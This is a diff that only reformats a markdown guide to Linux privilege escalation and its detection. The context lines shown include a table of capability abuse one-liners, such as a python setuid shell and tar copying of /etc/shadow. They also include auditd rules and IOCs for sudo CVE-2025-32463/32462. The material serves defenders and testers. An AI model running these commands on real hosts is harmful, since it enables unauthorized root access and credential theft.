@@ -178,7 +178,7 @@ capsh --print
 ```
 
 | Capability | Primitive | Exploit |
-| ------------|-----------|---------|
+| ------------ | ----------- | --------- |
 | `cap_setuid+ep` | become uid 0 | `./python3 -c 'import os;os.setuid(0);os.system("/bin/bash")'`; perl/ruby/node equivalents |
 | `cap_setgid+ep` | become gid 0 (then read group-readable secrets) | `os.setgid(0)` then access `/etc/shadow` via shadow group on some distros |
 | `cap_dac_read_search+ep` | read ANY file | `./tar -cvf /tmp/s.tar /etc/shadow && tar -xf /tmp/s.tar`; or `gdb`/`vim`/`zip` file-read |
@@ -215,6 +215,7 @@ level: high
 ```
 
 **auditd:**
+
 ```
 -w /etc/nsswitch.conf -p wa -k nss_change                 # fake nsswitch in chroot tree
 -a always,exit -F arch=b64 -S execve -F exe=/usr/bin/sudo -k sudo_exec
@@ -223,6 +224,7 @@ level: high
 ```
 
 **IOCs / EDR:**
+
 - CVE-2025-32463: syslog `sudo` entry with `CHROOT=`; a fresh dir containing `etc/nsswitch.conf` +
   `libnss_*.so.2`; `gcc -shared` immediately before a `sudo -R`.
 - CVE-2025-32462: `sudo` with `-h <name>` not paired with `-l`, where `<name>` != real hostname.
@@ -245,10 +247,10 @@ Elastic ships a prebuilt rule **"Potential CVE-2025-32463 Sudo Chroot Execution 
 
 ## References
 
-- Stratascale, **CVE-2025-32463 sudo chroot** — https://www.stratascale.com/ (Stratascale CRU advisory)
-- Sudo project, **CVE-2025-32462 host option advisory** — https://www.sudo.ws/security/advisories/host_any/
-- oss-security CVE-2025-32462 — https://www.openwall.com/lists/oss-security/2025/06/30/2
-- Help Net Security, sudo LPE fixes — https://www.helpnetsecurity.com/2025/07/01/sudo-local-privilege-escalation-vulnerabilities-fixed-cve-2025-32462-cve-2025-32463/
-- CISA KEV (CVE-2025-32463) — https://www.cisa.gov/known-exploited-vulnerabilities-catalog
-- **GTFOBins** (SUID/sudo/capabilities tables) — https://gtfobins.github.io
-- HackTricks, *Linux Capabilities* — https://book.hacktricks.xyz/linux-hardening/privilege-escalation/linux-capabilities
+- Stratascale, **CVE-2025-32463 sudo chroot** — <https://www.stratascale.com/> (Stratascale CRU advisory)
+- Sudo project, **CVE-2025-32462 host option advisory** — <https://www.sudo.ws/security/advisories/host_any/>
+- oss-security CVE-2025-32462 — <https://www.openwall.com/lists/oss-security/2025/06/30/2>
+- Help Net Security, sudo LPE fixes — <https://www.helpnetsecurity.com/2025/07/01/sudo-local-privilege-escalation-vulnerabilities-fixed-cve-2025-32462-cve-2025-32463/>
+- CISA KEV (CVE-2025-32463) — <https://www.cisa.gov/known-exploited-vulnerabilities-catalog>
+- **GTFOBins** (SUID/sudo/capabilities tables) — <https://gtfobins.github.io>
+- HackTricks, *Linux Capabilities* — <https://book.hacktricks.xyz/linux-hardening/privilege-escalation/linux-capabilities>
